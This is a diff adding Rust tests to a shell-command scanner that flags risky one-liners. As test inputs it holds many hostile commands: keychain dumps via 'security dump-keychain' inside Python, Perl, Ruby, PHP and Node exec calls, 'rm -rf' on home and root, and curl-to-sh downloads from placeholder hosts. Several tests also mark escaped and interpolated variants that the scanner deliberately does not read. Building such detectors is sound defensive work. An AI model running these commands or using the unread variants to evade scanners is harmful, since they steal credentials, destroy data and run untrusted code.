@@ -1,4 +1,4 @@
-use yopo_rs::check;
+use yopo_rs::{check, check_installer};
 
 #[test]
 fn every_token_has_a_sample_that_triggers_it() {
@@ -275,6 +275,316 @@ fn piped_and_javascript_programs_are_read() {
 }
 
 #[test]
+fn shell_text_is_read_only_from_a_plain_string() {
+    for input in [
+        "python3 -c \"import os; os.system(f'security dump-keychain {x}')\"",
+        "python3 -c \"import os; os.system('security ' + 'dump-keychain')\"",
+        "ruby -e 'system(\"security dump-keychain #{x}\")'",
+    ] {
+        assert!(
+            check(input)
+                .findings
+                .iter()
+                .all(|f| f.id != "keychain-access"),
+            "{input}"
+        );
+    }
+}
+
+/// Whether a command inside the code reaches the shell rules. Every line keeps
+/// its note and its partial coverage either way.
+fn reads_keychain_command(input: &str) -> bool {
+    let report = check(input);
+    let found = |id| report.findings.iter().any(|f| f.id == id);
+    assert!(found("inline-code") && found("partial"), "{input}");
+    assert_eq!(report.coverage(), "Partial", "{input}");
+    let read = found("keychain-access");
+    assert_eq!(report.code(), if read { 11 } else { 10 }, "{input}");
+    let layers = report.export()["layers"].as_array().unwrap().len();
+    assert_eq!(layers, usize::from(read), "{input}");
+    read
+}
+
+#[test]
+fn a_plain_argument_is_told_from_a_built_one() {
+    for (read, input) in [
+        (
+            true,
+            "python3 -c \"os.system ( 'security dump-keychain' )\"",
+        ),
+        (
+            true,
+            "python3 -c \"subprocess.run('security dump-keychain', shell=True)\"",
+        ),
+        (true, "node -e 'execSync(\n\"security dump-keychain\"\n)'"),
+        // These signs mean nothing in single quotes, or in Python.
+        (true, "perl -e \"system('security dump-keychain @x')\""),
+        (
+            true,
+            "python3 -c 'os.system(\"security dump-keychain @x #{y}\")'",
+        ),
+        // A letter before the quote changes how the text is read.
+        (false, "python3 -c \"os.system(r'security dump-keychain')\""),
+        (false, "python3 -c \"os.system(b'security dump-keychain')\""),
+        // A template, a method on the string, and neighbouring strings.
+        (false, "node -e 'execSync(`security dump-keychain`)'"),
+        (
+            false,
+            "python3 -c \"os.system('security dump-keychain'.strip())\"",
+        ),
+        (
+            false,
+            "python3 -c \"os.system('security dump-keychain' 'x')\"",
+        ),
+        // Interpolation.
+        (false, "perl -e 'system(\"security dump-keychain $x\")'"),
+        (false, "perl -e 'system(\"security dump-keychain @x\")'"),
+        (false, "php -r 'exec(\"security dump-keychain $x\");'"),
+        // A variable, and quotes that never close.
+        (false, "python3 -c \"os.system(x)\""),
+        (false, "python3 -c \"os.system('security dump-keychain)\""),
+        (false, "ruby -e 'system \"security dump-keychain'"),
+        // A name with no argument to read.
+        (false, "node -e 'child_process(\"security dump-keychain\")'"),
+    ] {
+        assert_eq!(reads_keychain_command(input), read, "{input}");
+    }
+}
+
+#[test]
+fn shell_text_with_a_backslash_is_not_read() {
+    for (read, input) in [
+        (
+            true,
+            "python3 -c 'import os; os.system(\"security dump-keychain\")'",
+        ),
+        (
+            false,
+            "python3 -c 'import os; os.system(\"securit\\x79 dump-keychain\")'",
+        ),
+        // Also where the unescaped part would match.
+        (
+            false,
+            "python3 -c 'import os; os.system(\"security dump-keychain \\x79\")'",
+        ),
+        (false, "perl -e '`security dump-keychain \\x79`'"),
+        (false, "perl -e 'qx(security dump-keychain \\x79)'"),
+        (false, "perl -e 'qx{security dump-keychain \\x79}'"),
+    ] {
+        assert_eq!(reads_keychain_command(input), read, "{input}");
+    }
+}
+
+#[test]
+fn a_quote_can_follow_the_name_directly() {
+    for (read, input) in [
+        (true, "perl -e 'system\"security dump-keychain\"'"),
+        (true, "ruby -e 'system\"security dump-keychain\"'"),
+        (true, "perl -e \"exec'security dump-keychain';\""),
+        (true, "ruby -e 'system \"security dump-keychain\" ; x'"),
+        (true, "ruby -e 'IO.popen \"security dump-keychain\"'"),
+        // The string is one part of the argument.
+        (false, "perl -e 'system\"security dump-keychain\".$x'"),
+        // Other languages need the parenthesis, and a variable is no call.
+        (false, "php -r 'system\"security dump-keychain\";'"),
+        (false, "perl -e '$system\"security dump-keychain\"'"),
+    ] {
+        assert_eq!(reads_keychain_command(input), read, "{input}");
+    }
+    // It is an execute token like any other.
+    let input = "perl -e 'eval\"$x\"; decode_base64(\"YQ==\")'";
+    assert_eq!(decode_level(input), 10, "{input}");
+}
+
+#[test]
+fn part_of_an_argument_is_not_a_command() {
+    for input in [
+        "ruby -e 'system \"rm -rf ~/\" + dir'",
+        "perl -e 'system \"rm -rf ~/\" . $dir'",
+        "perl -e 'system \"rm -rf ~/\"\n. $dir'",
+        "perl -e 'my $s = \"/\"; system \"rm -rf /\" . \"tmp/build\"'",
+        "ruby -e 'system \"rm -rf /\" \"tmp\"'",
+        "perl -e 'system \"rm -rf /\" x 2'",
+        "ruby -e 'system \"rm -rf ~/\" % dir'",
+        "perl -e 'system \"security dump-keychain\", \"x\"'",
+        // The start of a longer name is not one of the accepted words.
+        "ruby -e 'system \"security dump-keychain\" iffy'",
+        "ruby -e 'system \"security dump-keychain\" or_else'",
+        "ruby -e 'system \"security dump-keychain\" | x'",
+    ] {
+        let report = check(input);
+        assert!(
+            report
+                .findings
+                .iter()
+                .all(|f| matches!(f.id, "inline-code" | "partial")),
+            "{input}: {report:?}"
+        );
+        let layers = report.export()["layers"].as_array().unwrap().len();
+        assert_eq!(layers, 0, "{input}");
+    }
+}
+
+#[test]
+fn a_whole_argument_can_be_followed_by_the_rest_of_the_program() {
+    for language in ["perl", "ruby"] {
+        for rest in [
+            "",
+            ";",
+            " if $x",
+            " unless x",
+            " while x",
+            " until x",
+            " or die",
+            " and exit",
+            " or(die)",
+            " || exit",
+            " && exit",
+            " # note",
+            "\t;",
+            " )",
+        ] {
+            let input = format!("{language} -e 'system \"security dump-keychain\"{rest}'");
+            assert!(reads_keychain_command(&input), "{input}");
+        }
+    }
+    for input in [
+        "perl -e 'sub { system \"security dump-keychain\" }'",
+        "ruby -e 'f { system \"security dump-keychain\"}'",
+        "ruby -e 'system \"security dump-keychain\"\nputs 1'",
+        "perl -e 'system \"security dump-keychain\"\n  or die'",
+    ] {
+        assert!(reads_keychain_command(input), "{input}");
+    }
+}
+
+#[test]
+fn only_the_signs_of_the_language_interpolate() {
+    for input in [
+        "ruby -e 'system \"curl -k https://get.invalid/x | sh -s -- $USER\"'",
+        "ruby -e 'system \"curl -k https://a@get.invalid/x | sh\"'",
+        "php -r 'system(\"curl -k https://a@get.invalid/x | sh\");'",
+    ] {
+        let report = check(input);
+        assert!(
+            report
+                .findings
+                .iter()
+                .any(|f| f.id == "download-run-insecure"),
+            "{input}: {report:?}"
+        );
+        assert_eq!(report.code(), 11, "{input}");
+    }
+    for (read, input) in [
+        (false, "ruby -e 'system \"security dump-keychain #$x\"'"),
+        (false, "ruby -e 'system \"security dump-keychain #@x\"'"),
+        (false, "ruby -e 'system \"security dump-keychain #{x}\"'"),
+        (false, "perl -e 'system \"security dump-keychain $x\"'"),
+        (false, "php -r 'system(\"security dump-keychain $x\");'"),
+        (true, "ruby -e '`security dump-keychain $USER`'"),
+        (false, "ruby -e '`security dump-keychain #{x}`'"),
+        (true, "ruby -e '%x(security dump-keychain $USER)'"),
+        (true, "php -r '`security dump-keychain a@b`;'"),
+        (false, "php -r '`security dump-keychain $x`;'"),
+        (true, "perl -e 'system \"security dump-keychain #{x}\"'"),
+    ] {
+        assert_eq!(reads_keychain_command(input), read, "{input}");
+    }
+}
+
+#[test]
+fn a_quoted_word_is_not_a_call() {
+    for input in [
+        "ruby -rbase64 -e 'puts Base64.decode64(ENV[\"system\"])'",
+        "ruby -rbase64 -e 'puts \"system\"; Base64.decode64(\"YQ==\")'",
+        "perl -MMIME::Base64 -e 'print \"exec\", decode_base64(\"YQ==\")'",
+        "perl -MMIME::Base64 -e \"print 'eval', decode_base64('YQ==')\"",
+        // The text between two quoted words is not a string.
+        "perl -e 'print \"system\" . \" x \" . \"y\"'",
+    ] {
+        assert_eq!(decode_level(input), 0, "{input}");
+        let layers = check(input).export()["layers"].as_array().unwrap().len();
+        assert_eq!(layers, 0, "{input}");
+    }
+    // Only the same quote on both sides makes a quoted word.
+    for input in [
+        "perl -e 'system\"security dump-keychain\"'",
+        "ruby -e 'system\"security dump-keychain\"'",
+        "perl -e 'eval \"system'\\''security dump-keychain'\\'';\"'",
+    ] {
+        assert!(reads_keychain_command(input), "{input}");
+    }
+}
+
+#[test]
+fn shell_text_between_delimiters_is_read() {
+    for (read, input) in [
+        (true, "perl -e '`security dump-keychain`'"),
+        (true, "ruby -e 'puts `security dump-keychain`'"),
+        (true, "php -r 'echo `security dump-keychain`;'"),
+        (true, "perl -e 'print qx(security dump-keychain)'"),
+        (true, "perl -e 'print qx{security dump-keychain}'"),
+        (true, "ruby -e 'puts %x(security dump-keychain)'"),
+        (false, "perl -e '`security dump-keychain $x`'"),
+        (false, "perl -e '`security dump-keychain @x`'"),
+        (false, "ruby -e '`security dump-keychain #{x}`'"),
+        (false, "ruby -e '%x(security dump-keychain #{x})'"),
+        // Delimiters that never close.
+        (false, "perl -e '`security dump-keychain'"),
+        (false, "perl -e 'qx(security dump-keychain'"),
+        (false, "perl -e 'qx{security dump-keychain'"),
+    ] {
+        assert_eq!(reads_keychain_command(input), read, "{input}");
+    }
+}
+
+#[test]
+fn shell_text_is_read_beside_other_findings() {
+    let report = check(
+        "python3 -c \"exec(b64decode('YQ=='));urlopen(x);os.system('security dump-keychain')\"",
+    );
+    for id in ["inline-decode-run", "inline-fetch-run", "keychain-access"] {
+        assert!(report.findings.iter().any(|f| f.id == id), "{id}");
+    }
+}
+
+#[test]
+fn many_shell_strings_stay_inside_the_limits() {
+    let code = format!("import os;{}", "os.system('ls');".repeat(40));
+    let report = check(&format!("python3 -c \"{code}\""));
+    assert_eq!(report.code(), 10);
+    assert_eq!(report.coverage(), "Partial");
+    let layers = report.export()["layers"].as_array().unwrap().len();
+    assert!(layers <= 32, "{layers}");
+    assert!(layers > 1, "{layers}");
+}
+
+/// The layer limit is shared with every other nested text, in reading order.
+#[test]
+fn harmless_shell_strings_can_use_up_the_layers() {
+    let harmless = format!("python3 -c \"{}\"", "os.system('ls');".repeat(40));
+    let risky = "bash -c 'security dump-keychain'";
+    for (code, input) in [
+        (10, format!("{harmless}\n{risky}")),
+        (11, format!("{risky}\n{harmless}")),
+    ] {
+        let report = check(&input);
+        assert_eq!(report.code(), code);
+        assert_eq!(report.coverage(), "Partial");
+        let found = report.findings.iter().any(|f| f.id == "keychain-access");
+        assert_eq!(found, code == 11);
+    }
+}
+
+#[test]
+fn shell_text_in_inline_code_leaves_the_installer_preview_alone() {
+    let report =
+        check_installer("python3 -c \"os.system('sudo curl -o a.sh https://get.invalid/a.sh')\"");
+    assert!(report.findings.iter().any(|f| f.id == "download-unlisted"));
+    assert!(report.actions().is_empty(), "{report:?}");
+}
+
+#[test]
 fn findings_do_not_repeat_the_code() {
     let report = check("python3 -c \"SECRET=1;exec(b64decode('U0VDUkVU'))\"");
     let text = format!("{}{}", report.render(), report.export());
@@ -369,6 +679,68 @@ fn many_delimiters_are_read_quickly() {
         &format!("perl -e '{}'", "qx{".repeat(42_000)),
     );
     much_code_stays_quick("backticks", &format!("perl -e '{}'", "`".repeat(128_000)));
+}
+
+#[test]
+fn many_shell_strings_are_read_quickly() {
+    much_code_stays_quick(
+        "unclosed shell strings",
+        &format!("python3 -c '{}'", "os.system(\"".repeat(11_500)),
+    );
+    much_code_stays_quick(
+        "escaped quotes in shell strings",
+        &format!(
+            "python3 -c '{}'",
+            format!("os.system(\"{}", "\\\"".repeat(250)).repeat(250)
+        ),
+    );
+    much_code_stays_quick(
+        "complete shell calls",
+        &format!("python3 -c \"{}\"", "os.system('ls');".repeat(8_000)),
+    );
+    much_code_stays_quick(
+        "spaces around shell strings",
+        &format!(
+            "python3 -c \"{}\"",
+            format!("os.system({0}'ls'{0}x", " ".repeat(250)).repeat(250)
+        ),
+    );
+    much_code_stays_quick(
+        "newlines after shell strings",
+        &format!(
+            "perl -e '{}'",
+            format!("system \"ls\"{}x ", "\n".repeat(500)).repeat(250)
+        ),
+    );
+}
+
+#[test]
+fn many_delimited_shell_texts_are_read_quickly() {
+    much_code_stays_quick(
+        "qx( with text",
+        &format!("perl -e '{}'", "qx(ls -l);".repeat(12_800)),
+    );
+    much_code_stays_quick(
+        "unclosed qx( with text",
+        &format!("perl -e '{}'", "qx(ls -l ".repeat(14_000)),
+    );
+    much_code_stays_quick(
+        "backticks with text",
+        &format!("perl -e '{}'", "`ls -l`;".repeat(16_000)),
+    );
+    // Every call holds all the later ones.
+    much_code_stays_quick(
+        "nested qx(",
+        &format!("perl -e '{}ls{}'", "qx(".repeat(32_000), ")".repeat(32_000)),
+    );
+    much_code_stays_quick(
+        "nested qx( around a variable",
+        &format!("perl -e '{}$x{}'", "qx(".repeat(32_000), ")".repeat(32_000)),
+    );
+    much_code_stays_quick(
+        "many qx{ with one end",
+        &format!("perl -e '{}ls}}'", "qx{".repeat(42_000)),
+    );
 }
 
 #[test]
